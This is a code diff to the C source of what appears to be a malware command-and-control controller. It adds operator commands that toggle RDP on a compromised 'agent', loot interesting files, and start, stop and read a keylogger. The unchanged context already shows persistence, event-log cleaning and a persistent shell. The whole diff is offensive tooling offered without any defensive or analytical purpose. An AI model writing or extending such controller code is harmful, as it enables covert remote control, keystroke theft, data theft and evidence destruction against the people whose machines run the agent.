@@ -434,6 +434,12 @@ static void print_help(void)
     printf("    watchdog           Install watchdog service\n");
     printf("    watchdog_stop      Uninstall watchdog service\n");
     printf("    clean_logs         Clean event log artifacts\n");
+    printf("    rdp_on             Enable RDP on agent\n");
+    printf("    rdp_off            Disable RDP on agent\n");
+    printf("    loot [path]        Scan for interesting files\n");
+    printf("    keylog_start       Start keylogger\n");
+    printf("    keylog_stop        Stop keylogger\n");
+    printf("    keylog_read        Read captured keystrokes\n");
     printf("    shell_stop         Stop the persistent shell\n");
     printf("    info               Get system info from agent\n");
     printf("    sessions           List active sessions\n");
@@ -592,6 +598,49 @@ int main(void)
                 int seq = s ? session_next_seq(s->id) : 1;
                 queue_command(CMD_CLEAN_LOGS, "", seq);
                 printf("[controller] queued: clean_logs (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "rdp_on") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_RDP_ON, "", seq);
+                printf("[controller] queued: rdp_on (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "rdp_off") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_RDP_OFF, "", seq);
+                printf("[controller] queued: rdp_off (seq %d)\n", seq);
+                continue;
+            }
+            if (strncmp(line, "loot", 4) == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                const char *path = (line[4] == ' ' && line[5]) ? line + 5 : "";
+                queue_command(CMD_LOOT, path, seq);
+                printf("[controller] queued: loot (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "keylog_start") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_KEYLOG_START, "", seq);
+                printf("[controller] queued: keylog_start (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "keylog_stop") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_KEYLOG_STOP, "", seq);
+                printf("[controller] queued: keylog_stop (seq %d)\n", seq);
+                continue;
+            }
+            if (strcmp(line, "keylog_read") == 0) {
+                session_t *s = session_first_active();
+                int seq = s ? session_next_seq(s->id) : 1;
+                queue_command(CMD_KEYLOG_READ, "", seq);
+                printf("[controller] queued: keylog_read (seq %d)\n", seq);
                 continue;
             }
 
